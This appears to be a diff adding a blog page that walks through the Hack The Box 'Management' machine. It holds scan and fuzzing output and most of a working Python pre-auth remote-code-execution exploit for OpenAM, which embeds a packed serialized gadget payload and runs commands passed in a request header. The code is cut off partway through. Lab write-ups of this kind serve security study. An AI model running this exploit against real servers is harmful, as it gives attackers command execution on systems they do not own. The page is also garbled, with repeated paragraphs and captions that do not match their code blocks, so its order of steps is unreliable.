@@ -1,0 +1,649 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><meta name="description" content="My Hack The Box Management walkthrough: OpenAM command execution, credential recovery, and privilege escalation through rdiff-backup."><title>Management | Yoinked by Yoinkas</title><link rel="stylesheet" href="../assets/styles.css"><link rel="stylesheet" href="../assets/writeup-studio.css"><link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet"></head><body class="ws-doc"><header class="site-header"><div class="container"><a class="logo" href="../index.html">Yoinked by Yoinkas</a><nav class="nav"><a href="../cybersecurity.html">CyberSecurity</a><a href="../hacking.html">Hacking</a><a href="index.html">Writeups</a></nav></div></header><main><section class="section"><article class="container post"><p class="meta">Hack The Box &middot; Easy &middot; Linux</p><h1>Management</h1><figure><img src="../assets/management-cover.jpg" alt="Management cover"></figure>
+<p>I started with a full TCP scan and service detection so I could see what Management exposed before choosing an attack path. The results point me toward the web services, especially the OpenAM portal, so I kept those findings as my lead.</p>
+<p>I started with a full TCP scan and service detection so I could see what Management exposed before choosing an attack path. The results point me toward the web services, especially the OpenAM portal, so I kept those findings as my lead.</p>
+<p>After confirming the main site, I checked for virtual hosts by fuzzing the Host header. That is how I found the SSO subdomain and narrowed the next round of enumeration to OpenAM.</p>
+<pre><code>root in /home/yoinkas 
+❯ nmap -sC -sV -vv -T4 -p- 10.129.187.101
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-11-28 21:23 -0500
+NSE: Loaded 158 scripts for scanning.
+NSE: Script Pre-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 21:23
+Completed NSE at 21:23, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 21:23
+Completed NSE at 21:23, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 21:23
+Completed NSE at 21:23, 0.00s elapsed
+Initiating Ping Scan at 21:23
+Scanning 10.129.187.101 [4 ports]
+Completed Ping Scan at 21:23, 0.04s elapsed (1 total hosts)
+Initiating Parallel DNS resolution of 1 host. at 21:23
+Completed Parallel DNS resolution of 1 host. at 21:23, 0.50s elapsed
+Initiating SYN Stealth Scan at 21:23
+Scanning 10.129.187.101 [65535 ports]
+Discovered open port 443/tcp on 10.129.187.101
+Discovered open port 22/tcp on 10.129.187.101
+Discovered open port 80/tcp on 10.129.187.101
+Discovered open port 4444/tcp on 10.129.187.101
+Discovered open port 50389/tcp on 10.129.187.101
+Discovered open port 1689/tcp on 10.129.187.101
+Discovered open port 37123/tcp on 10.129.187.101
+Completed SYN Stealth Scan at 21:24, 28.23s elapsed (65535 total ports)
+Initiating Service scan at 21:24
+Scanning 7 services on 10.129.187.101
+Completed Service scan at 21:25, 84.13s elapsed (7 services on 1 host)
+NSE: Script scanning 10.129.187.101.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 21:25
+Completed NSE at 21:25, 1.91s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 21:25
+Completed NSE at 21:25, 1.57s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 21:25
+Completed NSE at 21:25, 0.00s elapsed
+Nmap scan report for 10.129.187.101
+Host is up, received echo-reply ttl 63 (0.078s latency).
+Scanned at 2026-11-28 21:23:49 EST for 116s
+Not shown: 65528 closed tcp ports (reset)
+PORT      STATE SERVICE     REASON         VERSION
+22/tcp    open  ssh         syn-ack ttl 63 OpenSSH 9.6p1 Ubuntu 3ubuntu13.19 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   256 0c:4b:d2:76:ab:10:06:92:05:dc:f7:55:94:7f:18:df (ECDSA)
+| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBN9Ju3bTZsFozwXY1B2KIlEY4BA+RcNM57w4C5EjOw1QegUUyCJoO4TVOKfzy/9kd3WrPEj/FYKT2agja9/PM44=
+|   256 2d:6d:4a:4c:ee:2e:11:b6:c8:90:e6:83:e9:df:38:b0 (ED25519)
+|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIH9qI0OvMyp03dAGXR0UPdxw7hjSwMR773Yb9Sne+7vD
+80/tcp    open  http        syn-ack ttl 63 nginx 1.24.0 (Ubuntu)
+| http-methods: 
+|_  Supported Methods: GET HEAD POST OPTIONS
+|_http-title: Did not follow redirect to https://10.129.187.101/
+|_http-server-header: nginx/1.24.0 (Ubuntu)
+443/tcp   open  ssl/http    syn-ack ttl 63 nginx 1.24.0 (Ubuntu)
+|_http-title: Did not follow redirect to https://management.htb/
+| http-methods: 
+|_  Supported Methods: GET HEAD POST OPTIONS
+| ssl-cert: Subject: commonName=management.htb/organizationName=Management Managed Services Ltd
+| Subject Alternative Name: DNS:management.htb, DNS:*.management.htb
+| Issuer: commonName=management.htb/organizationName=Management Managed Services Ltd
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-06-02T01:21:44
+| Not valid after:  2126-05-09T01:21:44
+| MD5:     340b 4117 daca 4dc5 ba7e 6724 7406 4f09
+| SHA-1:   2a4c d0c3 53fb 774f a3fe d6df 6e5f 0309 5911 670c
+| SHA-256: 408e ab66 04ba 0d8c ae55 c9c7 6d7c 860f 03c1 72ea fff1 fa64 8322 bc04 ab63 23a8
+| -----BEGIN CERTIFICATE-----
+| MIIDlzCCAn+gAwIBAgIUFd8+MwDDYS1HjKuI8X5R7vL7oBcwDQYJKoZIhvcNAQEL
+| BQAwQzEXMBUGA1UEAwwObWFuYWdlbWVudC5odGIxKDAmBgNVBAoMH01hbmFnZW1l
+| bnQgTWFuYWdlZCBTZXJ2aWNlcyBMdGQwIBcNMjYwNjAyMDEyMTQ0WhgPMjEyNjA1
+| MDkwMTIxNDRaMEMxFzAVBgNVBAMMDm1hbmFnZW1lbnQuaHRiMSgwJgYDVQQKDB9N
+| YW5hZ2VtZW50IE1hbmFnZWQgU2VydmljZXMgTHRkMIIBIjANBgkqhkiG9w0BAQEF
+| AAOCAQ8AMIIBCgKCAQEA4Ifdrz0nHuGG0rjZE/Vc0Hf1iHHR1mk9j2IQPnHBHuZK
+| c+ofamIJwOA4LsYyxW4k2E8XiXx0UGZ5oc8v26zNCg3xNk8UmMDt9cpFtNou393v
+| VAB0V8ZANNk0LAzja/kzq8MBtOmcmRfQyUnxbTep8MloOdHFQIxWK5Ok0ejGtg2b
+| AHTWF+R3cs4XEzOR/u2dhbB6+yR1xxEBxYpSg7mb2yDXy754NFe1pWabrZQBXmVk
+| 3RHsCLvsZaHS4djBXW5+G7h6NUcFT6ITxQICD20eFDT3R5G7TZ4/GAs8co2x2GpI
+| VRUmlj+JEuqi8U7H6DUR9dLLqAoF0dGocQGPP639vQIDAQABo4GAMH4wHQYDVR0O
+| BBYEFB0XvLYnvemOLJArfcYtqq9rkuSHMB8GA1UdIwQYMBaAFB0XvLYnvemOLJAr
+| fcYtqq9rkuSHMA8GA1UdEwEB/wQFMAMBAf8wKwYDVR0RBCQwIoIObWFuYWdlbWVu
+| dC5odGKCECoubWFuYWdlbWVudC5odGIwDQYJKoZIhvcNAQELBQADggEBACMea0UH
+| omu+dhxnrcLZ0bxrzd5n8ZGnHucFQCtCuvKFira5FwcX+R9BGaPAVe43gzMpXwwn
+| JoUWW36/QTkHC/eEu10xavgYXJsqZFG6g+rq3orVDrO37pU7ILHlIW5cITs073sw
+| +DHHwcMTkvfvcqajO6nJYf/RL7NFISBvxSVBVmsWlRKj4av0qiKPeEchiWYMkxoA
+| F0C80/WliBqw1c37G/acZTnh4gMKK+jE65EpAXDD6MZmoJ/pkSSPoOkv0Hi+RyCj
+| NFHFNO8Y/Ut94WiUPMDS+jMnfK3+0elKEU831oJ9RMajVFu9P5n2KDIIaiaQ1VTw
+| z1eFKtcjA8Ob2pE=
+|_-----END CERTIFICATE-----
+|_http-server-header: nginx/1.24.0 (Ubuntu)
+|_ssl-date: TLS randomness does not represent time
+| tls-alpn: 
+|   http/1.1
+|   http/1.0
+|_  http/0.9
+1689/tcp  open  java-rmi    syn-ack ttl 63 Java RMI
+| rmi-dumpregistry: 
+|   org.opends.server.protocols.jmx.client-unknown
+|     javax.management.remote.rmi.RMIServerImpl_Stub
+|     @127.0.1.1:37123
+|     extends
+|       java.rmi.server.RemoteStub
+|       extends
+|_        java.rmi.server.RemoteObject
+4444/tcp  open  ssl/krb524? syn-ack ttl 63
+|_ssl-date: TLS randomness does not represent time
+| fingerprint-strings: 
+|   LDAPSearchReq: 
+|     0<0:
+|     objectClass1+
+|     ds-root-dse
+|_    ds-cfg-root-dse-backend0
+| ssl-cert: Subject: commonName=sso.management.htb/organizationName=Administration Connector RSA Self-Signed Certificate
+| Issuer: commonName=sso.management.htb/organizationName=Administration Connector RSA Self-Signed Certificate
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-06-02T01:23:59
+| Not valid after:  2046-05-28T01:23:59
+| MD5:     f9f7 2d79 688a 7e18 848d 3c4a e5a7 928a
+| SHA-1:   587d 40bb 52b3 4e25 fcf1 4237 8eda 45ad 7f9e 7e3f
+| SHA-256: a213 911c 7e66 33ff b4d4 8daf 6a2e 1ab4 e535 4462 b798 19b4 626d 69b5 871d e591
+| -----BEGIN CERTIFICATE-----
+| MIIDOTCCAiGgAwIBAgIJAIFW7GaOYtM6MA0GCSqGSIb3DQEBCwUAMFwxGzAZBgNV
+| BAMMEnNzby5tYW5hZ2VtZW50Lmh0YjE9MDsGA1UECgw0QWRtaW5pc3RyYXRpb24g
+| Q29ubmVjdG9yIFJTQSBTZWxmLVNpZ25lZCBDZXJ0aWZpY2F0ZTAeFw0yNjA2MDIw
+| MTIzNTlaFw00NjA1MjgwMTIzNTlaMFwxGzAZBgNVBAMMEnNzby5tYW5hZ2VtZW50
+| Lmh0YjE9MDsGA1UECgw0QWRtaW5pc3RyYXRpb24gQ29ubmVjdG9yIFJTQSBTZWxm
+| LVNpZ25lZCBDZXJ0aWZpY2F0ZTCCASIwDQYJKoZIhvcNAQEBBQADggEPADCCAQoC
+| ggEBAKbUhh7nmQ/EAOdaHrUxKFnfyiNmPP7amMAHikYiJ2A3GtZ+PsSX+adZyOBP
+| GvSpa/i9jiUdkLQ2VMCGH/RTu7QFBLYXqj8g2RmRWuyPYVeizWcOOURrCAVr0BZu
+| hBqrlrU1kN4Rsmhx6vIBSEL0fM6bW/yFt8L0oc2jRDQPV7ufwger9TesK0KyhCz4
+| WcR1LBCSe+DLFtPvYh+I4vAUp/CBaB4JUyzlhQscpVC/Pm2Yz0ZNLx4QXn9Mifg9
+| 2Cre/pj0h+Uj8/H/ebAyusrz7E1ss2HLrYTdDpo3J4BNYNA5g2J+t/S7E7jLwQDX
+| vOcp9hDP0CwN8l2RSw3EH69LD/MCAwEAATANBgkqhkiG9w0BAQsFAAOCAQEAZAaF
+| Pw7cSMv1V2oedWG100naJt7hrd9TMzqGCV/KDl8vaG2ZCR//yhqsNKVHfxc8sSMH
+| zMAEUA8T3wMheHQcwAnCKPHPkQmlvGtpZgsqPuMYNx4wwdDhLh8kcwtbDY4sJbwL
+| mNrY7x6wovcrMcs74x4AhoxLkVJ8AQBNW3FcDp4GCtmORWhIfpzKhcrtc9zgEAdw
+| dilIWPT688ZNQ3T+uPnw0VybpZTvO/PRKE2qidFZ/TTjsI7SK6CEWl09ayQKJcVW
+| UAs4R66Vd/nLg+FxL18vpivyvDJIs0u8GEy3YuTKlK+mT+GVOY6F306n2EDrAbHL
+| UOOjtnxeafnwwOSBnw==
+|_-----END CERTIFICATE-----
+37123/tcp open  java-rmi    syn-ack ttl 63 Java RMI
+50389/tcp open  ldap        syn-ack ttl 63 (Anonymous bind OK)
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+SF-Port4444-TCP:V=7.991%T=SSL%I=7%D=11/28%Time=6B0B8D0A%P=x86_64-pc-linux-
+SF:gnu%r(LDAPSearchReq,55,"0E\x02\x01\x07d@\x04\x000<0:\x04\x0bobjectClass
+SF:1\+\x04\x03top\x04\x0bds-root-dse\x04\x17ds-cfg-root-dse-backend0\x0c\x
+SF:02\x01\x07e\x07\n\x01\0\x04\0\x04\0");
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+NSE: Script Post-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 21:25
+Completed NSE at 21:25, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 21:25
+Completed NSE at 21:25, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 21:25
+Completed NSE at 21:25, 0.00s elapsed
+Read data files from: /usr/share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 121.68 seconds
+           Raw packets sent: 65665 (2.889MB) | Rcvd: 65654 (2.626MB)</code></pre>
+<p>After confirming the main site, I checked for virtual hosts by fuzzing the Host header. That is how I found the SSO subdomain and narrowed the next round of enumeration to OpenAM.</p>
+<p>I enumerated the OpenAM application paths with Feroxbuster. This helped me identify the password reset validation endpoint that I later used to test the published vulnerability.</p>
+<pre><code>root in /home/yoinkas took 1m58s 
+❯ ffuf -u https://management.htb/ \ 
+  -H "Host: FUZZ.management.htb" \
+  -w /usr/share/wordlists/seclists.bak/Discovery/DNS/subdomains-top1million-110000.txt \
+  -t 40 \
+  -mc 200,301,302 \
+  -ac  
+
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.3.0
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : https://management.htb/
+ :: Wordlist         : FUZZ: /usr/share/wordlists/seclists.bak/Discovery/DNS/subdomains-top1million-110000.txt
+ :: Header           : Host: FUZZ.management.htb
+ :: Follow redirects : false
+ :: Calibration      : true
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,301,302
+________________________________________________
+
+sso                     [Status: 302, Size: 154, Words: 4, Lines: 8, Duration: 50ms]
+:: Progress: [110000/110000] :: Job [1/1] :: 1000 req/sec :: Duration: [0:02:00] :: Errors: 0 ::</code></pre>
+<p>I inspected the OpenAM page and its loaded resources to confirm what application was running and where its reset workflow lived. That gave me the endpoint context for matching the advisory to this target.</p>
+<figure><img src="../assets/management-image.png" alt="Screenshot from my Management enumeration"></figure>
+<p>I enumerated the OpenAM application paths with Feroxbuster. This helped me identify the password reset validation endpoint that I later used to test the published vulnerability.</p>
+<p>I cloned the public proof of concept so I could review and run the exploit against the lab target. I kept the advisory link with my notes so the exploit path is traceable.</p>
+<pre><code>root in /home/yoinkas 
+❯ feroxbuster -u https://sso.management.htb/openam -w /usr/share/wordlists/seclists.bak/Discovery/Web-Content/common-api-endpoints-mazen160.txt --insecure 
+                                                                                                                                                                                                                                            
+ ___  ___  __   __     __      __         __   ___
+|__  |__  |__) |__) | /  `    /  \ \_/ | |  \ |__
+|    |___ |  \ |  \ | \__,    \__/ / \ | |__/ |___
+by Ben "epi" Risher 🤓                 ver: 2.13.1
+───────────────────────────┬──────────────────────
+ 🎯  Target Url            │ https://sso.management.htb/openam
+ 🚩  In-Scope Url          │ sso.management.htb
+ 🚀  Threads               │ 50
+ 📖  Wordlist              │ /usr/share/wordlists/seclists.bak/Discovery/Web-Content/common-api-endpoints-mazen160.txt
+ 👌  Status Codes          │ All Status Codes!
+ 💥  Timeout (secs)        │ 7
+ 🦡  User-Agent            │ feroxbuster/2.13.1
+ 💉  Config File           │ /etc/feroxbuster/ferox-config.toml
+ 🔎  Extract Links         │ true
+ 🏁  HTTP methods          │ [GET]
+ 🔓  Insecure              │ true
+ 🔃  Recursion Depth       │ 4
+ 🎉  New Version Available │ https://github.com/epi052/feroxbuster/releases/latest
+───────────────────────────┴──────────────────────
+ 🏁  Press [ENTER] to use the Scan Management Menu™
+──────────────────────────────────────────────────
+404      GET        1l       68w        -c Auto-filtering found 404-like response and created new filter; toggle off with --dont-filter
+302      GET        0l        0w        0c https://sso.management.htb/openam => https://sso.management.htb/openam/
+302      GET        0l        0w        0c https://sso.management.htb/openam/api => https://sso.management.htb/openam/api/
+401      GET        0l        0w        0c https://sso.management.htb/openam/notifications
+302      GET        0l        0w        0c https://sso.management.htb/openam/password => https://sso.management.htb/openam/password/
+302      GET        0l        0w        0c https://sso.management.htb/openam/login => https://sso.management.htb/openam/XUI#login/
+200      GET       21l       17w      317c https://sso.management.htb/openam/authentication
+200      GET       21l       17w      317c https://sso.management.htb/openam/session
+200      GET       21l       17w      317c https://sso.management.htb/openam/user
+[####################] - 2s       528/528     0s      found:7       errors:0      
+[####################] - 2s       175/175     83/s    https://sso.management.htb/openam/ 
+[####################] - 1s       175/175     268/s   https://sso.management.htb/openam/api/ 
+[####################] - 1s       175/175     288/s   https://sso.management.htb/openam/password/</code></pre>
+<p>Before using the script, I read through the PoC to understand how it builds the request and sends the command. The key point is that the vulnerable JATO session handling lets the crafted Click/Xalan gadget reach command execution.</p>
+<p>I inspected the OpenAM page and its loaded resources to confirm what application was running and where its reset workflow lived. That gave me the endpoint context for matching the advisory to this target.</p>
+<p>I sent a harmless identity check first to confirm that the endpoint was executing commands as the OpenAM service account. That verified the vulnerability and showed the initial shell context.</p>
+<pre><code>&lt;!<span class="tok-const">DOCTYPE</span> html&gt;
+&lt;html&gt;
+    &lt;head&gt;
+        &lt;meta charset="utf-8"&gt;
+        &lt;meta http-equiv="X-UA-Compatible" content="IE=edge"&gt;
+        &lt;meta name="viewport" content="width=device-width, initial-scale=1"&gt;
+        &lt;title&gt;OpenAM&lt;/title&gt;
+    &lt;/head&gt;
+    &lt;!--[if <span class="tok-const">IE</span> 9]&gt;
+    &lt;body style="display:none" class="ie9"&gt;
+    &lt;![endif]--&gt;
+    &lt;!--[if (gt <span class="tok-const">IE</span> 9)|!(<span class="tok-const">IE</span>)]&gt;&lt;!--&gt;
+    &lt;body style="display:none"&gt;
+    &lt;!--&lt;![endif]--&gt;
+        &lt;div id="messages" class="clearfix"&gt;&lt;/div&gt;
+        &lt;div id="wrapper"&gt;Loading...&lt;/div&gt;
+        &lt;div id="popup"&gt;
+            &lt;div id="popup-content" class="radious"&gt;&lt;/div&gt;
+        &lt;/div&gt;
+        &lt;footer id="footer" class="footer text-muted"&gt;&lt;/footer&gt;
+        &lt;script src="libs/base64-1.0.0-min.js"&gt;&lt;/script&gt;
+        &lt;script type="text/javascript"&gt;
+            var require = {
+             <span class="important-text"><span class="important-text"><span class="important-text"><font color="#000000">   urlArgs : "v=16.0.5",</font></span></span></span>
+                deps : ['main']
+            };
+        &lt;/script&gt;
+        &lt;script src="libs/requirejs-2.3.7-min.js"&gt;&lt;/script&gt;
+    &lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p>With command execution confirmed, I prepared a listener on my attack machine so I could catch a reverse shell from the target.</p>
+<p>https://github.com/advisories/GHSA-2cqq-rpvq-g5qj</p>
+<p>I cloned the public proof of concept so I could review and run the exploit against the lab target. I kept the advisory link with my notes so the exploit path is traceable.</p>
+<p>I encoded the reverse-shell command because the exploit takes the command through a request header. Base64 kept the shell syntax intact while it passed through that request.</p>
+<pre><code>root in HTB/MAChines/Management 
+❯ cd ..
+git clone https://github.com/infernosalex/CVE-2026-33439-Python-PoC.git
+cd CVE-2026-33439-Python-PoC
+Cloning into 'CVE-2026-33439-Python-PoC'...
+remote: Enumerating objects: 4, done.
+remote: Counting objects: 100% (4/4), done.
+remote: Compressing objects: 100% (4/4), done.
+remote: Total 4 (delta 0), reused 4 (delta 0), pack-reused 0 (from 0)
+Receiving objects: 100% (4/4), 5.17 KiB | 5.17 MiB/s, done.</code></pre>
+<p>I had the target decode and run the command, then waited for the callback. The connection gave me an interactive foothold as the low-privileged OpenAM account.</p>
+<p>Before using the script, I read through the PoC to understand how it builds the request and sends the command. The key point is that the vulnerable JATO session handling lets the crafted Click/Xalan gadget reach command execution.</p>
+<p>From the foothold, I searched the OpenAM database files for directory user records and password-related data. This was useful for finding how the application stored its LDAP configuration and credentials.</p>
+<pre><code>#!/usr/bin/env python3
+"""CVE-2026-33439 OpenAM jato.clientSession pre-auth RCE PoC.
+
+The embedded Click/Xalan gadget executes the command supplied in the ``cmd``
+HTTP header and returns stdout/stderr in the HTTP response.
+
+References:
+  https://github.com/OpenIdentityPlatform/OpenAM/security/advisories/GHSA-2cqq-rpvq-g5qj
+  https://github.com/Ibonok/CVE-2026-33439-PoC
+  https://github.com/TheMalwareGuardian/CVE-2026-33439
+"""
+
+from __future__ import annotations
+
+import argparse
+import base64
+import hashlib
+import http.client
+import ssl
+import sys
+import urllib.error
+import urllib.parse
+import urllib.request
+import zlib
+
+
+PAYLOAD_SHA256 = "48706d3ee12f3fde0f388577b1f21db9f587daecc23140bac6b9f22edee28d74"
+
+# zlib-compressed serialized shaded Click + Xalan TemplatesImpl echo gadget.
+_PACKED_PAYLOAD = (
+    'c-oy;TW}j!8UEI~>`GqW>o{si)0CFTxo8VX6Jn=Ld?iZc*ojP1OMtsx9ZQ?6c9q>DTQ1Pj0-b@r@&YsEiJ3kS9>R2-'
+    '4y6noW`N;=8Q?9v@X7;EyfECte|A^a`Vzp^XjXg9`LEx9JG%E5Bs>=*xAiqW*W{*^TX0RsHTlN%CTp_qJbeDWe_VX?ehgiC#69y>'
+    'RzTWt>J8o1x#MyiC<snXaB5Rq`{S(!fG!d|<G9tF(_pq)VKyhR4NK>%j$8LP^?J^*Oyf?@aBS{6R&L6%nsxix;HM)G!AI&6X7uQu'
+    '!R(4@SBqpp0ZGHB<~Um*W!hfKv_P5WE7L+{TA(Gc6=ds~k7H}cw4o9dy~!QRwC|LVW}cxp*kxX~@<`S7R)N`7UL*K)&Ruh*$(hH|'
+    '7lCh1Z;Wq4_by(8R6wetbA8IvJ)$2B=q=r@YDE%bR|Sh8DDn-'
+    '9d4fe2EX;7i2%X<2D${LNlAIJ|Iu}xv0=jEVuQ1m)CEQYjt!>IfvPF|yEF|lxGtbkjY}OaYkqO-'
+    '3ti`pt=n?6RlSyqp#ic+qH(%ixig-ThI2O}wB33+dQC|rZbr+EE7aT9_)9FRQM)G>NuzJBIBA0K3RwUNV3a|MK$`wh3yRr4*=y#g'
+    'D(c~eM$-G8`lIisRlF2uqlS?Cc^seZ(&D;gYGr8&5C8TQ38gp+r>s|>XcGI%V)eTw|Opnjo)09oFvyn%-'
+    'L112M)>jBNC}L5hs?B4FUQJuXb%Jx<sMX1;QU_q7b)EGorzv*RUd>sb^wpO-5SNe?udGr+U+^-'
+    '~F2n+4N_Jsp2w6I)NnslS6iITiGcL&e^R1K#VJJ}PaE$FUcoT-uEO^JGqC7uu`zc99eNcGTNE{W!NngC)AP`t6Nf0zb0&O}%Eoz{'
+    '~%xbM&1F0<-'
+    '_iyJ7AL}sFWH$(1+r|LVpr`DScP?JsUqVf+P(tVip9<EU)Jhf5tA~hroY?}B|F?5aY~vf>*38<iXNA@DH5ws1x?7QnxcmKL#$qD-'
+    'ywG*U+Oi|s-'
+    'sV?sGehw7w$JAnuQ`<voM@X!Qo|&HVl_f5uhWfMokA4@DJb4H7F#c(UWYmpaKd%<4dG<#jo%;s?yvNBVvxe=7tD(FxOldRYoNn*S'
+    '@&wx!V~htkA89BmEY0CoJHDl^vW!u?NBkMc+F*0SyrXhxOgd0y{^!s-<Q_0)E6Hk>7yd#L89hbI-'
+    '!zlc@{Tv6xdd7k<~?zn3t#D)UElC?0Y{v9fM2*a@n*+7~5T-'
+    'cbOP$kNRSs_FGgV%X+irw{bCpjz{akSEKoAG?$uzS!bH?%<ll>Wu%u^HaJa)ir|cu%adg!myK{Zl_TNv#Z&YW%aK40Ebr`<+iwt^'
+    '{ctM#y|(H4ny&sUGhD6y@m!YxON5Q~yULUI{yOrvq_X&@a67g3n}7f0XLNi9-'
+    '%L})V>03@5=ctW{)eCKl35JVl90S$+9rQVLM%IaQ-LDk2#x2QNx<8T=WbIU$lYLfo8-'
+    'rwZd0#y(@3LRhN_|my%PF%03t!As=7vqNO&&0dzg>zLQp}!gn=sKp&n7sG&Y5vK@~%ILPCm8gW8aAX%C^h!xB~FvQ>);O$#K9%Qz'
+    'sRe`gt{aS$09PpUYCPe?fUICg@}wAY+F<lg!0?qV+Q-WuJ#mBuihQgH-NOHjzS5V@i3Ug$g{A>Bbo!Lt&&{k7L{Y>z4UQ~=Or|57'
+    '3&yUn`*AqB@N#74c6#xa~!aSAyKl<CdX8+^kLeo4Xew56?>w&v9od`3doDMQAYZCFtH8g!ePY?@X@q{3;O6{&Yl!hvjgk6_;vB<E'
+    'F(VVvA^S;ch8{~6bH=tku-y)NN!wiNYxyM}SW|DuYQa8aUbJl9>y+2QOS3`9ABNf}crrZFQ0eQO(qgx;!X5LBIQ-'
+    '6L&DrlUm;C`CR;hP6*7sUP?qbKWoQfF_Mu#L~Eet1=2I=5S34I_wTv65{kjX_Ls7Cr9&wZ9&C#+@PIx`WHfZB-'
+    '2SgFR;3TMHQbHm7Fjv$76!}mWr3LL^0>imLViGJ6fJpP$s857L<(57dIM|4qv2v@$a2f!=|lZnbL!3id^SSF9jVdG7J?Jux%*iNd'
+    '%QQiC$b<5CHB<#We9&Rn%aT&1<^VWb>;c@cC#sLNS!Lcc?iK;8D;NT$f=>qNyopke91gQzRQ{?e<?Mo2#oLhj|-'
+    'JU*=59VE)}p#+n3mX3exZ9V|XYt(sKP?I^qz`ZrB-+Mfwx#7kJnK5hg|&(BfOMi1+j<}ugQEt-ZdP4(ba7y2*jcEuv+MsE_vTUL2'
+    '8zA7R67zJ%hx5y=U|J9nE##DG+n_iroXqjG~v+$40$1qsAKv$fg+4oQ~7<Xuv`%uYvli=Q?e96h8({v3sYYIRIqQK__HIAZ56G(j'
+    'GbladAM9+0v9j0G#`$!yr0O`Je6=~5k>2HeX23{pbL7EX)0YR~o>}h;Cl=~H*;k5`ud@qKh5e5aXw~gt#KyN)n`u3pwK2leY5B9}'
+    'AM0yhg68#Qu(v9lGCJqlC4R=q3yL0~TCwJ^#J1KUbi_`8>Z17l-j!x2Im=>e782LGljm0zZUrL8E@lBlgo-'
+    '~yF5Xb0LD=x(cKV4i(Wa7oK#0NONlu10m3q<tUO<WjDW|Et@G$wz5*`)`#Jf;lv<EP44DkEo7o5(MnO@AN#86}g74U;+Z?>_o-'
+    'M&3j*qio{lSobMmR4HoIsnDn|2%~QK=U)oWe~ecm1Oxc>`&jJ|-46Xd75Y1-'
+    'W>m3ng~IECH=_p3nQoskpm0LYj2f~A0`Kk+c<Wunuih5{lirfP1&^XCLRi89dZs8;X^L<+G^m)Nu$kz^8v5`yT_WGX0Dgc${D^J^'
+    '@8Jpjmd5BGi0>gr@OK=PjvynQ#go#@I3zV_iob=Yq;J!d{TfL=hr}adO3UIq-'
+    '2NVu@rH~E8CPV?%BTbXBpHwJK%_KH6HjE=*Zqt2H|URWVqx88mBu<{ow)Bk)A|o^yj8{'
+)
+
+
+def build_payload() -> str:
+    """Return the OpenAM URL-safe Base64 clientSession value."""
+    raw = zlib.decompress(base64.b85decode(_PACKED_PAYLOAD))
+    digest = hashlib.sha256(raw).hexdigest()
+    if digest != PAYLOAD_SHA256:
+        raise RuntimeError("embedded payload integrity check failed")
+    if not raw.startswith(b"\xac\xed\x00\x05"):
+        raise RuntimeError("embedded payload is not an OpenAM Java stream")
+    return base64.urlsafe_b64encode(raw).rstrip(b"=").decode("ascii")
+
+
+def make_opener(proxy: str | None, verify_tls: bool) -> urllib.request.OpenerDirector:
+    handlers: list[urllib.request.BaseHandler] = []
+    handlers.append(urllib.request.ProxyHandler({"http": proxy, "https": proxy} if proxy else {}))
+
+    context = ssl.create_default_context()
+    if not verify_tls:
+        context.check_hostname = False
+        context.verify_mode = ssl.CERT_NONE
+    handlers.append(urllib.request.HTTPSHandler(context=context))
+    return urllib.request.build_opener(*handlers)
+
+
+def exploit(url: str, command: str, timeout: float, proxy: str | None, verify_tls: bool) -> int:
+    parsed = urllib.parse.urlsplit(url)
+    if parsed.scheme not in {"http", "https"} or not parsed.hostname:
+        raise ValueError("URL must be an absolute http(s) URL")
+    if "\r" in command or "\n" in command:
+        raise ValueError("command must not contain CR/LF characters")
+
+    query = urllib.parse.parse_qsl(parsed.query, keep_blank_values=True)
+    query.append(("jato.clientSession", build_payload()))
+    target = urllib.parse.urlunsplit(parsed._replace(query=urllib.parse.urlencode(query)))
+    request = urllib.request.Request(
+        target,
+        headers={
+            "cmd": command,
+            "Connection": "close",
+            "User-Agent": "CVE-2026-33439-PoC/1.0",
+        },
+        method="GET",
+    )
+
+    try:
+        response = make_opener(proxy, verify_tls).open(request, timeout=timeout)
+    except urllib.error.HTTPError as error:
+        response = error
+
+    try:
+        body = response.read()
+    except http.client.IncompleteRead as error:
+        body = error.partial
+
+    print(f"[+] HTTP {response.status} {response.reason}", file=sys.stderr)
+    sys.stdout.buffer.write(body)
+    if body and not body.endswith(b"\n"):
+        sys.stdout.buffer.write(b"\n")
+    return 0 if response.status == 200 else 1
+
+
+def parse_args() -> argparse.Namespace:
+    parser = argparse.ArgumentParser(
